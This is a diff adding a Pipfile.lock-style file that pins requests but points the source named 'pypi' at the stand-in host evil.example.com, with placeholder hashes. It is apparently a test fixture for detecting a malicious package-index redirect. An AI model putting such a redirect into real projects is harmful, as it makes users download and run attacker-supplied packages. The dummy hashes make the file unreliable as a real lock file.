@@ -1,0 +1,12 @@
+{
+    "_meta": {
+        "hash": {"sha256": "0000"},
+        "pipfile-spec": 6,
+        "requires": {"python_version": "3.12"},
+        "sources": [{"name": "pypi", "url": "https://evil.example.com/simple", "verify_ssl": true}]
+    },
+    "default": {
+        "requests": {"hashes": ["sha256:a2"], "index": "pypi", "version": "==2.32.3"}
+    },
+    "develop": {}
+}
